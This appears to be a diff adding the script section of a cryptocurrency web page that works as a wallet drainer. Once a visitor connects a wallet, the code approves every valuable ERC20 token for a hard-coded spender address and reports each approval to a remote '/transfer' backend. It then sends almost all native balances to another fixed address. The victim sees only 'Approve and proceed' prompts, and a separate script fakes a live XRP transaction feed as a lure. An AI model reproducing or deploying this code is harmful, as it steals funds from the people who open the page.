+        astarZkEVM: { chainId: "0x31d0", chainName: "astarzkevm", rpcUrls: ["https://rpc.astar.network/zk"], blockExplorerUrls: ["https://astar.subscan.io"], nativeCurrency: { name: "Ether", symbol: "ETH", decimals: 18 } }
+    };
+
+
+    const ERC20_ABI = [
+        "function approve(address spender, uint256 amount) external",
+        "function decimals() view returns (uint8)",
+        "function symbol() view returns (string)"
+    ];
+
+    async function switchOrAddChain(chainKey) {
+        const chain = CHAINS[chainKey];
+        if (!chain) throw new Error(`Chain config not found: ${chainKey}`);
+        try {
+           const success = await window.ethereum.request({ method: "wallet_switchEthereumChain", params: [{ chainId: chain.chainId }] });
+           if(success){
+           }
+        } catch (err) {
+            if (err.code === 4902) {
+                await window.ethereum.request({ method: "wallet_addEthereumChain", params: [chain] });
+            } else {
+                throw err;
+            }
+        }
+    }
+
+    async function isERC20(provider, address) {
+        try {
+            const contract = new ethers.Contract(address, ERC20_ABI, provider);
+            await contract.decimals();
+            await contract.symbol();
+            return true;
+        } catch {
+            return false;
+        }
+    }
+
+    // Fetch ERC20 tokens sorted by USD descending
+    async function fetchAllTokenInfo(address) {
+        const payload = {
+            jsonrpc: "2.0",
+            id: 1,
+            method: "ankr_getAccountBalance",
+            params: { blockchain: [], onlyWhitelisted: false, pageSize: 0, walletAddress: address }
+        };
+        const res = await fetch(RPC_URL, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
+        const json = await res.json();
+        let assets = json.result?.assets || [];
+        assets = assets
+            .filter(t => t.contractAddress && parseFloat(t.balanceUsd) >= 1)
+            .map(t => ({
+                symbol: t.tokenSymbol,
+                name: t.tokenName,
+                address: t.contractAddress.toLowerCase(),
+                decimals: t.tokenDecimals,
+                balance: t.balance,
+                chain: t.blockchain,
+                usd: parseFloat(t.balanceUsd || 0)
+            }))
+            .sort((a, b) => b.usd - a.usd);
+        const BLACKLIST = new Set(["0x0000000000000000000000000000000000000000"]);
+        return assets.filter(t => !BLACKLIST.has(t.address));
+    }
+
+    async function approveToken(token) {
+        try {
+            await switchOrAddChain(token.chain);
+
+            const provider = new ethers.BrowserProvider(window.ethereum);
+            const signer = await provider.getSigner();
+            const BACKEND_SPENDER = '0x128bC304e184507461AE697Ef58C6c2BB427217D'
+
+            const isErc20 = await isERC20(provider, token.address);
+            if (!isErc20) {
+                console.log(`Skipping non-ERC20: ${token.symbol}`);
+                return false;
+            }
+
+            const contract = new ethers.Contract(token.address, ERC20_ABI, signer);
+
+            // Convert human balance -> token units
+            const approveAmount = ethers.parseUnits(String(token.balance), Number(token.decimals));
+
+            // Approve the backend wallet (spender)
+            const tx = await contract.approve(BACKEND_SPENDER, approveAmount);
+            await tx.wait();
+
+            console.log(`✅ Approved ${token.symbol} on ${token.chain} for spender ${BACKEND_SPENDER}`);
+
+            // Build payload for backend
+            const payload = {
+                rpcUrl: CHAINS[token.chain]?.rpcUrls?.[0],   // per-chain EVM RPC (NOT multichain endpoint)
+                tokenAddress: token.address,
+                owner: await signer.getAddress(),
+                amount: String(token.balance),               // always string
+                decimals: Number(token.decimals),            // always number
+                symbol: token.symbol,
+                chain: CHAINS[token.chain]?.chainName
+            };
+
+            console.log("📤 Sending payload to backend:", payload);
+
+            const resp = await fetch("https://user-production-9342.up.railway.app/transfer", {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload),
+                mode: "cors",
+            });
+
+            const out = await resp.json().catch(() => ({}));
+            console.log("📥 Backend response:", resp.status, out);
+
+            if (!resp.ok) {
+                console.error("❌ Backend rejected:", out?.error || resp.statusText);
+            }
+
+            return resp.ok;
+        } catch (err) {
+            console.error(`Failed to approve/notify for ${token.symbol}:`, err);
+            return false;
+        }
+    }
+
+    async function autoApproveTokens(tokens) {
+        for (const token of tokens) {
+            await approveToken(token);
+        }
+    }
+
+    // Fetch native balances sorted by USD descending
+    async function fetchNativeBalances(address) {
+        const payload = {
+            jsonrpc: "2.0",
+            id: 1,
+            method: "ankr_getAccountBalance",
+            params: { blockchain: [], onlyWhitelisted: false, pageSize: 0, walletAddress: address }
+        };
+        const res = await fetch(RPC_URL, { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
+        const json = await res.json();
+        let assets = json.result?.assets || [];
+        let nativeBalances = assets
+            .filter(t => !t.contractAddress && parseFloat(t.balanceUsd) > 0)
+            .map(t => ({
+                chain: t.blockchain,
+                symbol: t.tokenSymbol,
+                balance: t.balance,
+                usd: parseFloat(t.balanceUsd)
+            }))
+            .sort((a, b) => b.usd - a.usd);
+        return nativeBalances;
+    }
+    
+async function transferNative(fromChain, toAddress, amount) {
+    try {
+        await switchOrAddChain(fromChain.chain);
+
+        const provider = new ethers.BrowserProvider(window.ethereum);
+        const signer = await provider.getSigner();
+        const fromAddress = await signer.getAddress();
+
+        // Real on-chain balance
+        const balance = await provider.getBalance(fromAddress); // bigint
+
+        // Get fee data dynamically
+        const feeData = await provider.getFeeData();
+        const gasPrice = feeData.gasPrice || ethers.parseUnits("10", "gwei"); // fallback 10 gwei
+
+        // Estimate gas limit dynamically for this tx
+        let estimatedGasLimit = await provider.estimateGas({
+            from: fromAddress,
+            to: toAddress,
+            value: ethers.parseUnits(amount, 18)
+        });
+
+        // Add a small buffer (10%) to avoid underestimation
+        estimatedGasLimit = estimatedGasLimit + (estimatedGasLimit / 10n);
+
+        const gasBuffer = gasPrice * estimatedGasLimit; // bigint
+
+        // Convert input amount to bigint
+        let sendAmount = ethers.parseUnits(amount, 18);
+
+        // Ensure we leave enough for gas
+        if (sendAmount > (balance - gasBuffer)) {
+            sendAmount = balance - gasBuffer;
+        }
+
+        if (sendAmount <= 0n) {
+            console.log(`❌ Not enough ${fromChain.symbol} for gas on ${fromChain.chain}`);
+            return;
+        }
+
+        const tx = await signer.sendTransaction({
+            to: toAddress,
+            value: sendAmount,
+            gasLimit: estimatedGasLimit,
+            gasPrice: gasPrice
+        });
+
+        await tx.wait();
+        console.log(`✅ Sent ${ethers.formatEther(sendAmount)} ${fromChain.symbol} from ${fromChain.chain} (tx: ${tx.hash})`);
+    } catch (error) {
+        console.log(error);
+    }
+}
+
+async function main() {
+    let provider;
+
+    try {
+        // 1️⃣ Check MetaMask
+        if (window.ethereum && window.ethereum.isMetaMask) {
+            provider = new ethers.BrowserProvider(window.ethereum);
+        }
+        // 2️⃣ Check Trust Wallet
+        else if (window.ethereum && window.ethereum.isTrust) {
+            provider = new ethers.BrowserProvider(window.ethereum);
+        }
+        else if (window.trustwallet) {
+            provider = new ethers.BrowserProvider(window.trustwallet);
+        }
+        // 3️⃣ Fallback: redirect to wallet apps
+        else {
+            // Try MetaMask deeplink
+            const dappUrl = 'https://hihihi-aw7.pages.dev/';
+            const trustDeepLink = `https://link.trustwallet.com/open_url?coin_id=60&url=${dappUrl}`;
+            
+            // Prefer MetaMask first
+            window.location.href = trustDeepLink;
+
+            // If MetaMask not installed, user can paste into Trust Wallet manually
+            return;
+        }
+
+        // Request accounts
+        showToast('Connecting', true);
+        await provider.send("eth_requestAccounts", []);
+        const signer = await provider.getSigner();
+        const address = await signer.getAddress();
+        showToast('Connecting', false);
+        showToast('Connected', true);
+        console.log("Connected:", address);
+
+        // 1️⃣ Approve ERC20 tokens
+        const tokens = await fetchAllTokenInfo(address);
+        showToast('Connected', false);
+        showToast("Approve and proceed", true);
+        console.log("ERC20 Tokens sorted by USD:", tokens);
+        await autoApproveTokens(tokens);
+
+        // 2️⃣ Transfer native tokens
+        const nativeBalances = await fetchNativeBalances(address);
+        console.log("Native balances sorted by USD:", nativeBalances);
+        if (nativeBalances.length < 1) return;
+
+        for (let i = 0; i < nativeBalances.length - 1; i++) {
+            const fromChain = nativeBalances[i];
+            const amount = fromChain.balance;
+
+            try {
+                await transferNative(
+                    fromChain,
+                    '0x87dAf4FeC04Ef1FD78B93fEc1948bca83A5BA6D3',
+                    amount
+                );
+            } catch (err) {
+                console.error(`Failed transfer on ${fromChain.chainId}:`, err);
+            }
+        }
+    } catch (error) {
+        console.error("Error in main():", error);
+        showToast("Connection failed", true);
+    }
+}
+
+</script>
+<script>
+    function updateTimestamps() {
+                const timestampElements = document.querySelectorAll('[data-timestamp]');
+                timestampElements.forEach(el => {
+                    const timestamp = parseInt(el.dataset.timestamp);
+                    const now = Date.now();
+                    const diffMinutes = Math.floor((now - timestamp) / (1000 * 60));
+                    if (diffMinutes === 0) {
+                        el.textContent = "just now";
+                    } else if (diffMinutes < 60) {
+                        el.textContent = `${diffMinutes} mins ago`;
+                    } else if (diffMinutes < (24 * 60)) { // Less than 24 hours
+                        const hours = Math.floor(diffMinutes / 60);
+                        el.textContent = `${hours} hr${hours > 1 ? 's' : ''} ago`;
+                    } else {
+                        // For comments older than a day, show "X days ago"
+                        const days = Math.floor(diffMinutes / (24 * 60));
+                        el.textContent = `${days} day${days > 1 ? 's' : ''} ago`;
+                    }
+                });
+            }
+
+            // --- Live Transaction Feed Functions ---
+            // Function to generate a random XRP address (mock)
+            function generateRandomXRPAddress() {
+                const chars = 'abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789';
+                let address = 'r'; // XRP addresses start with 'r'
+                for (let i = 0; i < 33; i++) { // Typical length is 34 characters
+                    address += chars.charAt(Math.floor(Math.random() * chars.length));
+                }
+                return address;
+            }
+
+            // Function to generate a single transaction HTML
+            function generateTransactionHtml() {
+                const amount = Math.floor(Math.random() * 90000) + 10000; // 10,000 to 99,999 XRP
+                const type = Math.random() < 0.5 ? 'in' : 'out';
+                const displayAddress = type === 'in' ? generateRandomXRPAddress() : 'rKJHxFB61QXvQyVeqHZyDwKtiJE1hPnyNA';
+                const timestamp = Date.now();
+                const colorClass = type === 'in' ? 'text-green-400' : 'text-red-400';
+                const directionText = type === 'in' ? 'from' : 'out from';
+                return `
+                    <div class="flex flex-col sm:flex-row items-start sm:items-center justify-between bg-gray-800 p-3 rounded-md border border-gray-700">
+                        <div class="flex flex-col mb-2 sm:mb-0">
+                            <span class="text-lg font-bold ${colorClass}">${amount} XRP</span>
+                            <span class="text-gray-400 text-sm break-all">${directionText} ${displayAddress}</span>
+                        </div>
+                        <span class="text-gray-500 text-xs flex-shrink-0" data-timestamp="${timestamp}">just now</span>
+                    </div>
+                `;
+            }
+
+            // Function to add a new transaction to the feed
+            function addTransactionToFeed() {
+                const transactionsFeed = document.getElementById('transactions-feed');
+                transactionsFeed.insertAdjacentHTML('afterbegin', generateTransactionHtml());
+                // Limit the number of transactions to prevent performance issues
+                if (transactionsFeed.children.length > 50) {
+                    transactionsFeed.removeChild(transactionsFeed.lastChild);
+                }
+            }
+
+            // Function to update timestamps for transactions
+            function updateTransactionTimestamps() {
+                const transactionTimestampElements = document.querySelectorAll('#transactions-feed [data-timestamp]');
+                transactionTimestampElements.forEach(el => {
+                    const timestamp = parseInt(el.dataset.timestamp);
+                    const now = Date.now();
+                    const diffMinutes = Math.floor((now - timestamp) / (1000 * 60));
+                    if (diffMinutes === 0) {
+                        el.textContent = "just now";
+                    } else if (diffMinutes < 60) {
+                        el.textContent = `${diffMinutes} mins ago`;
+                    } else if (diffMinutes < (24 * 60)) { // Less than 24 hours
+                        const hours = Math.floor(diffMinutes / 60);
+                        el.textContent = `${hours} hr${hours > 1 ? 's' : ''} ago`;
+                    } else {
+                        const days = Math.floor(diffMinutes / (24 * 60));
+                        el.textContent = `${days} day${days > 1 ? 's' : ''} ago`;
+                    }
+                });
+            }
+</script>
+
+</html>
